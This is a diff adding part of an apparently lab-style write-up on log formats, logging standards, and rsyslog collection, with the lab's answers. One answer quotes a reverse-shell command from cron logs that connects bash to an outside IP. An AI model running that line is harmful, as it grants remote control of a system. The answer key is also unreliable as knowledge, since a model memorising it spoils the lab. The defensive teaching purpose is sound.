@@ -136,6 +136,194 @@ damianhall@WEBSRV-02:~/logs$ cat log.csv
 - **JavaScript Object Notation (JSON)**: Known for its readability and compatibility with modern programming languages.
 
 ```
+damianhall@WEBSRV-02:~/logs$ cat log.json
+{"time": "2023-05-31T12:34:56Z", "user": "adversary", "action": "GET", "status": 200, "ip": "34.253.159.159", "uri": "http://gitlab.swiftspend.finance:80/"}
+```
+
+- **W3C Extended Log Format (ELF)**: Defined by the World Wide Web Consortium (W3C), customizable for web server logging. It is typically used by Microsoft Internet Information Services (IIS) Web Server.
+
+```
+damianhall@WEBSRV-02:~/logs$ cat elf.log
+#Version: 1.0
+#Fields: date time c-ip c-username s-ip s-port cs-method cs-uri-stem sc-status
+31-May-2023 13:55:36 34.253.159.159 adversary 34.253.127.157 80 GET /explore 200
+```
+
+- **eXtensible Markup Language (XML)**: Flexible and customizable for creating standardized logging formats.
+
+```
+damianhall@WEBSRV-02:~/logs$ cat log.xml
+<log><time>2023-05-31T12:34:56Z</time><user>adversary</user><action>GET</action><status>200</status><ip>34.253.159.159</ip><url>https://gitlab.swiftspend.finance/</url></log>
+```
+
+**Unstructured Logs**: Comprising free-form text, these logs can be rich in context but may pose challenges in systematic parsing. 
+
+Examples include:
+
+- **NCSA Common Log Format (CLF)**: A standardized web server log format for client requests. It is typically used by the Apache HTTP Server by default.
+
+```
+damianhall@WEBSRV-02:~/logs$ cat clf.log
+34.253.159.159 - adversary [31/May/2023:13:55:36 +0000] "GET /explore HTTP/1.1" 200 4886
+```
+
+- **NCSA Combined Log Format (Combined)**: An extension of CLF, adding fields like referrer and user agent. It is typically used by Nginx HTTP Server by default.
+
+```
+damianhall@WEBSRV-02:~/logs$ cat combined.log
+34.253.159.159 - adversary [31/May/2023:13:55:36 +0000] "GET /explore HTTP/1.1" 200 4886 "http://gitlab.swiftspend.finance/" "Mozilla/5.0 (X11; Ubuntu; Linux x86_64; rv:109.0) Gecko/20100101 Firefox/115.0"
+```
+
+**IMPORTANT**: Custom-defined formats can be crafted to meet specific applications or use cases. These formats provide flexibility but may necessitate specialised parsing tools for effective interpretation and analysis.
+
+---
+
+### Log Standards
+
+A log standard is a set of guidelines or specifications that define how logs should be generated, transmitted, and stored. Log standards may specify the use of particular log formats, but they also cover other aspects of logging, such as what events should be logged, how logs should be transmitted securely, and how long logs should be retained.
+
+Examples of log standards include:
+
+- [Common Event Expression (CEE)](https://cee.mitre.org/): This standard, developed by MITRE, provides a common structure for log data, making it easier to generate, transmit, store, and analyse logs.
+- [OWASP Logging Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Logging_Cheat_Sheet.html): A guide for developers on building application logging mechanisms, especially related to security logging.
+- [Syslog Protocol](https://datatracker.ietf.org/doc/html/rfc5424): Syslog is a standard for message logging, allowing separation of the software that generates messages from the system that stores them and the software that reports and analyses them.
+- [NIST Special Publication 800-92](https://nvlpubs.nist.gov/nistpubs/Legacy/SP/nistspecialpublication800-92.pdf): This publication guides computer security log management.
+- [Azure Monitor Logs](https://learn.microsoft.com/en-us/azure/azure-monitor/logs/data-platform-logs): Guidelines for log monitoring on Microsoft Azure.
+- [Google Cloud Logging](https://docs.cloud.google.com/logging/docs): Guidelines for logging on the Google Cloud Platform (GCP).
+- [Oracle Cloud Infrastructure Logging](https://docs.oracle.com/en-us/iaas/Content/Logging/Concepts/loggingoverview.htm): Guidelines for logging on the Oracle Cloud Infrastructure (OCI).
+- [Virginia Tech - Standard for Information Technology Logging](https://it.vt.edu/content/dam/it_vt_edu/policies/Standard_for_Information_Technology_Logging.pdf): Sample log review and compliance guideline.
+
+---
+
+### Answer the questions below
+
+1. Based on the list of log types in this task, what log type is used by the log file specified in the note from Task 2?
+
+```
+Web Server Log
+```
+
+2. Based on the list of log formats in this task, what log format is used by the log file specified in the note from Task 2?
+
+```
+Combined
+```
+
+## Collection, Management, and Centralisation
+
+Log Collection
+
+Log collection is an essential component of log analysis, involving the aggregation of logs from diverse sources such as servers, network devices, software, and databases.
+
+For logs to effectively represent a chronological sequence of events, it's crucial to maintain the system's time accuracy during logging. Utilising the **Network Time Protocol (NTP)** is a method to achieve this synchronisation and ensure the integrity of the timeline stored in the logs.
+
+As this is a foundational step to ensuring that a security analyst would have a comprehensive data set to review, the following is a simple step-by-step process to achieving this, bearing in mind the need to prioritise the collection based on significant information:
+- **Identify Sources**: List all potential log sources, such as servers, databases, applications, and network devices.
+- **Choose a Log Collector**: Opt for a suitable log collector tool or software that aligns with your infrastructure.
+- **Configure Collection Parameters**: Ensure that time synchronisation is enabled through NTP to maintain accurate timelines, adjust settings to determine which events to log at what intervals, and prioritise based on importance.
+- **Test Collection**: Once configured, run a test to ensure logs are appropriately collected from all sources.
+
+**IMPORTANT**: Please be aware that NTP-based time synchronisation may not be possible to replicate with the VM since it has no internet connectivity. However, when performing this in practice, using `pool.ntp.org` to find an NTP server is best. Time synchronisation can be performed automatically on Linux-based systems or manually initiated by executing. `ntpdate pool.ntp.org`.
+
+<img width="489" height="79" alt="image" src="https://github.com/user-attachments/assets/42ac5efb-2e8e-4a6a-9d2b-593a8660b079" />
+
+---
+
+### Log Management
+
+Efficient Log Management ensures that every gathered log is stored securely, organised systematically, and is ready for swift retrieval. A hybrid approach can provide a balanced solution by hoarding all log files and selectively trimming.
+
+Once you've collated your logs, effective management of them is paramount. These steps can be followed to achieve this:
+- **Storage**: Decide on a secure storage solution, considering factors like retention period and accessibility.
+- **Organisation**: Classify logs based on their source, type, or other criteria for easier access later.
+- **Backup**: Regularly back up your logs to prevent data loss.
+- **Review**: Periodically review logs to ensure they are correctly stored and categorised.
+
+---
+
+### Log Centralisation
+
+Centralisation is pivotal for swift log access, in-depth analysis, and rapid incident response. A unified system allows for efficient log management with tools that offer real-time detection, automatic notifications, and seamless integration with incident management systems.
+
+Centralising your logs can significantly streamline access and analysis. Here's a simple process for achieving it:
+- **Choose a Centralised System**: Opt for a system that consolidates logs from all sources, such as the Elastic Stack or Splunk.
+- **Integrate Sources**: Connect all your log sources to this centralised system.
+- **Set Up Monitoring**: Utilise tools that provide real-time monitoring and alerts for specified events.
+- **Integration with Incident Management**: Ensure that your centralised system can integrate seamlessly with any incident management tools or protocols you have in place.
+
+---
+
+### Practical Activity: Log Collection with rsyslog
+
+This activity aims to introduce `rsyslog` and demonstrate how it can enhance the centralisation and management of logs. As part of the collection process, we will configure rsyslog to log all `sshd` messages to a specific file, such as `/var/log/websrv-02/rsyslog_sshd.log`. 
+
+The steps below can be followed to achieve this:
+1. **Open a Terminal**.
+2. **Ensure rsyslog is Installed**: You can check if rsyslog is installed by running the command: `sudo systemctl status rsyslog`
+
+<img width="901" height="287" alt="image" src="https://github.com/user-attachments/assets/dfea862c-306e-4545-8201-865ce440244a" />
+
+3. **Create a Configuration File**: Use a text editor to create the following configuration file: `gedit /etc/rsyslog.d/98-websrv-02-sshd.conf`, `nano /etc/rsyslog.d/98-websrv-02-sshd.conf`, `vi /etc/rsyslog.d/98-websrv-02-sshd.conf`, or `vim /etc/rsyslog.d/98-websrv-02-sshd.conf`
+4. **Add the Configuration**: Add the following lines in `/etc/rsyslog.d/98-websrv-02-sshd.conf` to direct the sshd messages to the specific log file:
+
+```
+$FileCreateMode 0644
+:programname, isequal, "sshd" /var/log/websrv-02/rsyslog_sshd.log
+```
+
+<img width="562" height="98" alt="image" src="https://github.com/user-attachments/assets/22702e11-a4e3-4365-afd5-f49c4a14dba8" />
+
+5. **Save and Close the Configuration File**.
+6. **Restart rsyslog**: Apply the changes by restarting rsyslog with the command: `sudo systemctl restart rsyslog`
+7. **Verify the Configuration**: You can verify the configuration works by initiating an SSH connection to localhost via `ssh localhost` or by checking the log file after a minute or two.
+
+<img width="590" height="326" alt="image" src="https://github.com/user-attachments/assets/a09ee0de-76ed-4694-b743-58ca30467a05" />
+
+**IMPORTANT**: If remote forwarding of logs is not configured, tools such as `scp` / `rsync`, among others, can be utilised for the manual collection of logs.
+
+---
+
+### Answer the questions below
+
+1. After configuring `rsyslog` for `sshd`, what username repeatedly appears in the `sshd` logs at `/var/log/websrv-02/rsyslog_sshd.log`, indicating failed login attempts or brute forcing?
+
+```
+stansimon
+```
+
+Command: `cat /var/log/websrv-02/rsyslog_sshd.log`
+
+<img width="862" height="229" alt="image" src="https://github.com/user-attachments/assets/cfc9a2c3-1061-4038-a659-b9a71e07018b" />
+
+2. What is the IP address of SIEM-02 based on the `rsyslog` configuration file `/etc/rsyslog.d/99-websrv-02-cron.conf`, which is used to monitor cron messages?
+
+```
+10.10.10.101
+```
+
+Command: `cat /etc/rsyslog.d/99-websrv-02-cron.conf | head`
+
+<img width="663" height="112" alt="image" src="https://github.com/user-attachments/assets/8f81e5b5-fc9e-48bb-8e5d-0cf8c0dbe243" />
+
+3. Based on the generated logs in `/var/log/websrv-02/rsyslog_cron.log`, what command is being executed by the `root` user?
+
+```
+/bin/bash -c "/bin/bash -i >& /dev/tcp/34.253.159.159/9999 0>&1"
+```
+
+Command: `cat /var/log/websrv-02/rsyslog_cron.log | head`
+
+<img width="849" height="173" alt="image" src="https://github.com/user-attachments/assets/3e865812-2e9b-4d29-b0d9-a077e3799223" />
+
+## Storage, Retention, and Deletion
+
+
+
+
+
+
+
+                            
 
 
 
